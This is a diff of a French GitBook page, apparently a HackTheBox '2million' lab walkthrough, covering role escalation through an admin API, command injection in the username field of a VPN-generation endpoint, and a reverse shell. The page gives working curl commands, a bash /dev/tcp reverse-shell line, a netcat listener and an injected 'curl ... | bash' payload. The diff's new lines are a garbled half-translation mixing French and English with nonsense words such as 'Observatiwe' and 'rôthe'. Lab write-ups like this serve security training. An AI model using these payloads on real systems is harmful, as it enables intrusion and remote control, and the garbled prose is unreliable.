@@ -1,20 +1,23 @@
-﻿---
+---
 icon: plug
+hidden: true
+noIndex: true
+noRobotsIndex: true
 ---
 
-# Abus d'API HackTheBox
+# Abus API Hackthebox
 
-## Exploitation de l'API HACKTHEBOX
+## Exploitation de the API HACKTHEBOX
 
 <figure><img src="../../.gitbook/assets/image (3026).png" alt=""><figcaption></figcaption></figure>
 
-#### Observation de l’API
+#### Observatiwe de l’API
 
-En visitant `/api`, on observe les routes disponibles
+En visitant `/api`, we observe the routes disponibles
 
 <figure><img src="../../.gitbook/assets/image (3027).png" alt=""><figcaption></figcaption></figure>
 
-#### Tentative de génération de config VPN (échec initial)
+#### Tentative de génératiwe de config VPN (échec initial)
 
 ```bash
 curl -v -X POST /
@@ -23,15 +26,15 @@ curl -v -X POST /
      http://2million.htb/api/v1/admin/vpn/generate
 ```
 
-Réponse : non autorisé.
+Réponse : unauthorized.
 
 <figure><img src="../../.gitbook/assets/image (458).png" alt=""><figcaption></figcaption></figure>
 
-#### Modification de notre rôle via l’API
+#### Modificatiwe de notre rôthe via l’API
 
 <figure><img src="../../.gitbook/assets/image (459).png" alt=""><figcaption></figcaption></figure>
 
-Nous testons la modification des paramètres utilisateur avec la route :
+We test the modificatiwe of paramètres user with the route :
 
 ```bash
 curl -X PUT /
@@ -64,7 +67,7 @@ curl -X PUT /
 
 <figure><img src="../../.gitbook/assets/image (460).png" alt=""><figcaption></figcaption></figure>
 
-#### Vérification de notre statut admin
+#### Vérificatiwe de notre statut admin
 
 ```bash
 curl -s -X GET /
@@ -89,7 +92,7 @@ curl -s -X POST /
 
 <figure><img src="../../.gitbook/assets/image (462).png" alt=""><figcaption></figcaption></figure>
 
-Tentative d’injection de commande dans le champ `username` :
+Tentative d’injection de commande in the field `username` :
 
 ```bash
 curl -s -X POST /
@@ -102,20 +105,20 @@ curl -s -X POST /
 
 #### Reverse Shell
 
-1. **Serveur de fichiers**
+1. **Serveur de files**
 
 ```bash
 echo 'bash -i >& /dev/tcp/10.10.14.88/443 0>&1' > index.html
 python3 -m http.server 80
 ```
 
-2. **Netcat en écoute**
+2. **Netcat en listener**
 
 ```bash
 nc -nvlp 443
 ```
 
-3. **Envoi de la commande**
+3. **Envoi de the commande**
 
 ```bash
 curl -s -X POST /
@@ -124,6 +127,6 @@ curl -s -X POST /
      http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan;curl http://10.10.14.88 | bash"}'    
 ```
 
-Nous obtenons un shell inversé
+We obten a reverse shell
 
 <figure><img src="../../.gitbook/assets/image (464).png" alt=""><figcaption></figcaption></figure>
